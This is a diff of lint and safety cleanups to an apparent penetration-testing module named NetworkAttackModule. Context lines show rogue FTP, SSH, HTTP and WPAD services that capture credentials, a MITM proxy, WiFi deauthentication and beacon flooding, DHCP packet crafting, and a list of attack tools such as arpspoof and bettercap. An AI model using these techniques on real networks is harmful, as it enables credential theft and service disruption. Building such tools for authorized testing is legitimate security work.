@@ -6,6 +6,7 @@
 """
 
 import subprocess
+from modules import safe_exec
 import socket
 import threading
 import time
@@ -51,13 +52,7 @@ class NetworkAttackModule:
     def run_command(self, cmd, timeout=30):
         """Execute a shell command and return stdout"""
         try:
-            result = subprocess.run(
-                cmd,
-                shell=True,
-                capture_output=True,
-                text=True,
-                timeout=timeout,
-            )
+            result = safe_exec.completed_pipe(cmd, timeout=timeout)
             return result.stdout + result.stderr
         except subprocess.TimeoutExpired:
             self.log(f"Command timed out after {timeout}s", "warning")
@@ -286,7 +281,7 @@ class NetworkAttackModule:
             try:
                 srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
                 srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-                srv.bind(("0.0.0.0", wpad_port))
+                srv.bind(("0.0.0.0", wpad_port))  # nosec B104 - rogue WPAD service binds all interfaces by design during an authorized test
                 srv.listen(5)
                 srv.settimeout(3)
                 self.log(f"[WPAD] PAC server on port {wpad_port}", "info")
@@ -348,7 +343,7 @@ class NetworkAttackModule:
                     xid = random.randint(0, 0xFFFFFFFF)
                     pkt = (
                         Ether(src=mac, dst="ff:ff:ff:ff:ff:ff")
-                        / IP(src="0.0.0.0", dst="255.255.255.255")
+                        / IP(src="0.0.0.0", dst="255.255.255.255")  # nosec B104 - crafted DHCP packet field, not a socket bind
                         / UDP(sport=68, dport=67)
                         / BOOTP(
                             op=1, htype=1, hlen=6,
@@ -673,7 +668,7 @@ class NetworkAttackModule:
             try:
                 srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
                 srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-                srv.bind(("0.0.0.0", port))
+                srv.bind(("0.0.0.0", port))  # nosec B104 - rogue service binds all interfaces by design during an authorized test
                 srv.listen(5)
                 srv.settimeout(3)
                 self.log(f"[SSH-R] Listening on port {port}", "info")
@@ -726,7 +721,7 @@ class NetworkAttackModule:
             try:
                 srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
                 srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-                srv.bind(("0.0.0.0", port))
+                srv.bind(("0.0.0.0", port))  # nosec B104 - rogue service binds all interfaces by design during an authorized test
                 srv.listen(5)
                 srv.settimeout(3)
                 self.log(f"[FTP-R] Listening on port {port}", "info")
@@ -736,7 +731,6 @@ class NetworkAttackModule:
                         conn, addr = srv.accept()
                         self.log(f"[FTP-R] Connection from {addr[0]}", "info")
                         conn.sendall(b"220 BlackSentinel FTP Server Ready\r\n")
-                        logged_in = False
                         username = None
                         while self.is_running:
                             data = conn.recv(1024)
@@ -760,7 +754,7 @@ class NetworkAttackModule:
                                     self.results.setdefault("ftp_captures", []).append(entry)
                                 self.log(f"[FTP-R] Captured: {username}:{password}", "success")
                                 conn.sendall(b"230 Login successful\r\n")
-                                logged_in = True
+                                _ = True
                             elif cmd_upper == "QUIT":
                                 conn.sendall(b"221 Goodbye\r\n")
                                 break
@@ -805,7 +799,7 @@ class NetworkAttackModule:
             try:
                 srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
                 srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-                srv.bind(("0.0.0.0", port))
+                srv.bind(("0.0.0.0", port))  # nosec B104 - rogue service binds all interfaces by design during an authorized test
                 srv.listen(5)
                 srv.settimeout(3)
                 self.log(f"[HTTP-R] Listening on port {port}", "info")
@@ -868,7 +862,7 @@ class NetworkAttackModule:
             try:
                 srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
                 srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-                srv.bind(("0.0.0.0", port))
+                srv.bind(("0.0.0.0", port))  # nosec B104 - rogue service binds all interfaces by design during an authorized test
                 srv.listen(10)
                 srv.settimeout(3)
                 self.log(f"[MITM-P] Proxy listening on port {port}", "info")
@@ -997,7 +991,7 @@ class NetworkAttackModule:
                 self.run_command(f"airport --channel={channel}")
             else:
                 self.run_command(f"iwconfig {interface} channel {channel}")
-            self.log(f"[WiFi-DEAUTH] Sending deauth frames…", "info")
+            self.log("[WiFi-DEAUTH] Sending deauth frames…", "info")
             while self.is_running:
                 try:
                     deauth = (
@@ -1043,7 +1037,7 @@ class NetworkAttackModule:
             while self.is_running:
                 try:
                     fake_mac = self._random_mac()
-                    name = f"{ssid}-{random.randint(1000,9999)}"
+                    name = f"{ssid}-{random.randint(1000, 9999)}"
                     beacon = (
                         Ether(src=fake_mac, dst="ff:ff:ff:ff:ff:ff")
                         / Raw(
@@ -1196,7 +1190,7 @@ class NetworkAttackModule:
         sniffed_pcap = f"{tmp_dir}/sniffed.pcap"
         cmd = f"tcpdump -i {interface} -c {count} -w {sniffed_pcap}"
         try:
-            result = self.run_command(cmd, timeout=60)
+            _ = self.run_command(cmd, timeout=60)
             self.log("Sniffing completed", "success")
             analyze_cmd = f"tshark -r {sniffed_pcap} -T fields -e ip.src -e ip.dst -e tcp.port"
             analysis = self.run_command(analyze_cmd)
@@ -1253,7 +1247,7 @@ class NetworkAttackModule:
 
         if platform.system() == "Windows":
             procs = ["arpspoof.exe", "bettercap.exe", "tcpdump.exe", "yersinia.exe",
-                      "dnsmasq.exe", "airbase-ng.exe"]
+                     "dnsmasq.exe", "airbase-ng.exe"]
         else:
             procs = ["arpspoof", "bettercap", "tcpdump", "yersinia", "dnsmasq", "airbase-ng"]
 
